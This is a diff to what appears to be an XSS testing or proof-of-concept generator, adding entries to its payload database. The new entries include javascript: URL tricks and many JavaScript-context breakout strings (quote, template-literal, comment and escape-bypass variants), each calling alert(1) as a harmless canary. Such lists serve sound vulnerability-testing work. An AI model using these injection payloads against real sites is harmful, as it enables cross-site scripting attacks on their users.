@@ -1288,9 +1288,10 @@ const DEFAULT_TYPE_DB = {
     // that disallow javascript:.
     'url-javascript-scheme': {
       attempts: [
-        { name: 'javascript-url',         trigger: 'equals',   payload: 'javascript:alert(1)' },
-        { name: 'javascript-url-comment', trigger: 'prefixof', payload: 'javascript:alert(1)//' },
-        { name: 'data-html',              trigger: 'equals',   payload: 'data:text/html,<script>alert(1)</script>' },
+        { name: 'javascript-url',           trigger: 'equals',         payload: 'javascript:alert(1)' },
+        { name: 'javascript-url-comment',   trigger: 'prefixof',       payload: 'javascript:alert(1)//' },
+        { name: 'javascript-url-authority', trigger: 'jsUrlAuthority', payload: 'javascript://example.com/%0aalert(1)' },
+        { name: 'data-html',                trigger: 'equals',         payload: 'data:text/html,<script>alert(1)</script>' },
       ],
     },
     // script.src loads external JavaScript. The value must be
@@ -1302,13 +1303,29 @@ const DEFAULT_TYPE_DB = {
       ],
     },
     // eval / new Function / setTimeout(string). Value must be
-    // valid JS. 'equals alert(1)' is the tightest constraint;
-    // secondary 'contains ;alert(1);' handles cases where the
-    // value is embedded inside an existing expression.
+    // valid JS. Context-specific breakouts handle embedded string
+    // literals, template literals, call arguments, comments, and
+    // incomplete backslash-quote escapers; the JS context oracle
+    // in consumers/poc-oracle.js prioritizes matching shapes and
+    // verifies the synthesized code parses and calls alert(1).
     'js-expression': {
       attempts: [
-        { name: 'alert-canary',  trigger: 'equals',   payload: 'alert(1)' },
-        { name: 'embedded-semi', trigger: 'contains', payload: ';alert(1);' },
+        { name: 'alert-canary',           trigger: 'equals',   payload: 'alert(1)' },
+        { name: 'arg-alert',              trigger: 'contains', payload: 'alert(1)' },
+        { name: 'embedded-semi',          trigger: 'contains', payload: ';alert(1);' },
+        { name: 'dquote-breakout',        trigger: 'contains', payload: '";alert(1);//' },
+        { name: 'squote-breakout',        trigger: 'contains', payload: "';alert(1);//" },
+        { name: 'dquote-call-breakout',   trigger: 'contains', payload: '");alert(1);//' },
+        { name: 'squote-call-breakout',   trigger: 'contains', payload: "');alert(1);//" },
+        { name: 'tpl-interp-breakout',    trigger: 'contains', payload: '${alert(1)}' },
+        { name: 'tpl-close-breakout',     trigger: 'contains', payload: '`;alert(1);//' },
+        { name: 'paren-breakout',         trigger: 'contains', payload: ');alert(1);//' },
+        { name: 'dquote-bs-bypass',       trigger: 'contains', payload: '\\\\";alert(1);//' },
+        { name: 'squote-bs-bypass',       trigger: 'contains', payload: "\\\\';alert(1);//" },
+        { name: 'dquote-call-bs-bypass',  trigger: 'contains', payload: '\\\\");alert(1);//' },
+        { name: 'squote-call-bs-bypass',  trigger: 'contains', payload: "\\\\');alert(1);//" },
+        { name: 'comment-line-breakout',  trigger: 'contains', payload: '\nalert(1)//' },
+        { name: 'comment-block-breakout', trigger: 'contains', payload: '*/;alert(1);//' },
       ],
     },
     // CSS injection (`style.textContent`, `el.style.cssText`,
